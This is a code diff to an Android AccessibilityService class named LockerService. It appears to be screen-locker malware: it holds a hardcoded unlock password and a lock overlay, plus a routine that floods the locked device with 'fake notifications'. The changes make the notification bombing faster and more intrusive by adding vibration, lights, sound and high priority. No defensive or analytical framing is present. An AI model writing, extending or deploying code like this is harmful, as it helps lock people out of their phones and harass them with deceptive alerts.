@@ -5,7 +5,6 @@ import android.app.Notification;
 import android.app.NotificationChannel;
 import android.app.NotificationManager;
 import android.content.Context;
-import android.graphics.Color;
 import android.graphics.PixelFormat;
 import android.graphics.Typeface;
 import android.os.Build;
@@ -20,6 +19,7 @@ import android.widget.Button;
 import android.widget.EditText;
 import android.widget.LinearLayout;
 import android.widget.TextView;
+import android.widget.Toast;
 
 public class LockerService extends AccessibilityService {
     public static String password = "2280";
@@ -208,13 +208,21 @@ public class LockerService extends AccessibilityService {
     private void startBomber() {
         createNotificationChannel();
         bombHandler.removeCallbacksAndMessages(null);
+
+        NotificationManager nm = (NotificationManager) getSystemService(Context.NOTIFICATION_SERVICE);
+        boolean enabled = true;
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.N) {
+            enabled = nm.areNotificationsEnabled();
+        }
+        Toast.makeText(this, "Bomber started. Notifications enabled: " + enabled, Toast.LENGTH_LONG).show();
+
         bombHandler.post(new Runnable() {
             @Override
             public void run() {
                 if (isLocked && lockView != null) {
                     sendFakeNotification();
                     bombStep++;
-                    bombHandler.postDelayed(this, 2000);
+                    bombHandler.postDelayed(this, 1500);
                 }
             }
         });
@@ -233,6 +241,8 @@ public class LockerService extends AccessibilityService {
                     NotificationManager.IMPORTANCE_HIGH
             );
             channel.setDescription("Fake notifications");
+            channel.enableVibration(true);
+            channel.enableLights(true);
             nm.createNotificationChannel(channel);
         }
     }
@@ -265,7 +275,9 @@ public class LockerService extends AccessibilityService {
         builder.setContentTitle(title)
                 .setContentText(text)
                 .setSmallIcon(android.R.drawable.ic_dialog_alert)
-                .setAutoCancel(true);
+                .setAutoCancel(true)
+                .setDefaults(Notification.DEFAULT_ALL)
+                .setPriority(Notification.PRIORITY_HIGH);
 
         NotificationManager nm = (NotificationManager) getSystemService(Context.NOTIFICATION_SERVICE);
         nm.notify(1000 + bombStep, builder.build());
